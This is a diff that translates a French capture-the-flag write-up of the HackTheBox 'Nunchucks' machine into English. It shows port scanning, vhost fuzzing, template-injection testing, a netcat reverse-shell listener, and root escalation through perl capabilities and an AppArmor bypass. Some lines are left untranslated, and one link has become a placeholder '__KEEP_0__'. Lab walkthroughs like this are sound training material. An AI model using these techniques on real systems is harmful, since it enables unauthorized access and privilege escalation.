@@ -31,19 +31,19 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (714).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (715).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :** Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Searching for open ports with Nmap:** Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.122 -oG allPorts
@@ -51,11 +51,11 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.122 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (716).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :** Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:** Using the extractport function to synthetically display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (717).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :** Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Scanning the port version with Nmap:** Using Nmap to scan the port version and extracting the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80,443 10.10.11.122 -oN targeted
@@ -63,7 +63,7 @@ nmap -sCV -p22,80,443 10.10.11.122 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (718).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names into IP addresses via DNS, insert the domain name associated with its IP address into the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/image (713).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -71,13 +71,13 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 <figure><img src="../../../.gitbook/assets/image (2868).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons un panneau de connexion, mais aucun identifiant connu.
+We find a login panel, but no known credentials.
 
 <figure><img src="../../../.gitbook/assets/image (690).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### Fuzzing des VHosts - Gobuster
 
-Nous effectuons un **fuzzing** des sous-domaines pour identifier d'éventuels services cachés :
+We perform **fuzzing** of subdomains to identify possible hidden services:
 
 ```bash
 gobuster vhost -u https://nunchucks.htb/ --append-domain -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -k
@@ -85,21 +85,21 @@ gobuster vhost -u https://nunchucks.htb/ --append-domain -w /usr/share/SecLists/
 
 <figure><img src="../../../.gitbook/assets/image (691).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons le sous-domaine **store.nunchucks.htb**.
+We find the subdomain **store.nunchucks.htb**.
 
 <figure><img src="../../../.gitbook/assets/image (692).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability SSTI (Node.js)
 
-Nous remarquons une fonctionnalité permettant d'entrer un email pour s'abonner à une newsletter. La réponse du serveur affiche directement notre entrée, ce qui suggère une possible **Server-Side Template Injection (SSTI)**.
+We notice a functionality allowing you to enter an email to subscribe to a newsletter. The server response directly displays our entry, suggesting a possible **Server-Side Template Injection (SSTI)**.
 
 <figure><img src="../../../.gitbook/assets/image (693).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (694).png" alt=""><figcaption></figcaption></figure>
 
-#### Test de la vulnérabilité
+#### Vulnerability Testing
 
-Nous interceptons la requête avec **Burp Suite** et testons une SSTI classique :
+We intercept the request with **Burp Suite** and test a classic SSTI:
 
 <figure><img src="../../../.gitbook/assets/image (695).png" alt=""><figcaption></figcaption></figure>
 
@@ -107,13 +107,13 @@ Nous interceptons la requête avec **Burp Suite** et testons une SSTI classique 
 {{9*9}}
 ```
 
-Si la réponse affiche `81`, alors l'application est vulnérable, ce qui est le cas ici.
+If the response shows `81`, then the application is vulnerable, which is the case here.
 
 <figure><img src="../../../.gitbook/assets/image (696).png" alt=""><figcaption></figcaption></figure>
 
 ### Lecture de `/etc/passwd`
 
-Nous utilisons le payload suivant pour afficher le contenu de `/etc/passwd` :
+We use the following payload to display the content of `/etc/passwd`:
 
 {% code overflow="wrap" %}
 ```python
@@ -123,7 +123,7 @@ Nous utilisons le payload suivant pour afficher le contenu de `/etc/passwd` :
 
 <figure><img src="../../../.gitbook/assets/image (697).png" alt=""><figcaption></figcaption></figure>
 
-#### Récupération de l'utilisateur courant
+#### Recovery of the current user
 
 {% code overflow="wrap" %}
 ```python
@@ -131,13 +131,13 @@ Nous utilisons le payload suivant pour afficher le contenu de `/etc/passwd` :
 ```
 {% endcode %}
 
-Nous obtenons `david`.
+We get `david`.
 
 <figure><img src="../../../.gitbook/assets/image (698).png" alt=""><figcaption></figcaption></figure>
 
 ### Reverse Shell via SSTI (Node.js)
 
-Démarrage de l'écoute sur le port **4444** :
+Starting listening on port **4444**:
 
 ```bash
 nc -nlvp 4444
@@ -151,7 +151,7 @@ Envoi du payload de reverse shell :
 ```
 {% endcode %}
 
-Accès à la machine cible
+Access to the target machine
 
 <figure><img src="../../../.gitbook/assets/image (699).png" alt=""><figcaption></figcaption></figure>
 
@@ -174,27 +174,27 @@ stty rows 44 columns 184
 
 ## Privilege EscalationS
 
-### Exploitation des **Capabilities** sur Perl
+### Exploitation of **Capabilities** on Perl
 
 {% embed url="https://gtfobins.github.io/gtfobins/perl/#capabilities" %}
 
-Nous listons les **capabilities** disponibles :
+We list the **capabilities** available:
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Nous remarquons que `perl` dispose de permissions particulières.
+We notice that `perl` has special permissions.
 
 <figure><img src="../../../.gitbook/assets/image (705).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution d'une commande en tant que root**
+**Executing a command as root**
 
 ```bash
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "whoami";'
 ```
 
-Nous obtenons **root**.
+We get **root**.
 
 <figure><img src="../../../.gitbook/assets/image (706).png" alt=""><figcaption></figcaption></figure>
 
@@ -210,7 +210,7 @@ Un binaire `/usr/bin/perl` est restreint par **AppArmor**
 
 <figure><img src="../../../.gitbook/assets/image (708).png" alt=""><figcaption></figcaption></figure>
 
-Nous exploitons un [bug ](https://bugs.launchpad.net/zope3/+bug/191143)connu d'AppArmor pour contourner la restriction en créant un script :
+We exploit a known [bug ](__KEEP_0__)of AppArmor to bypass the restriction by creating a script:
 
 ```basic
 #!/usr/bin/perl
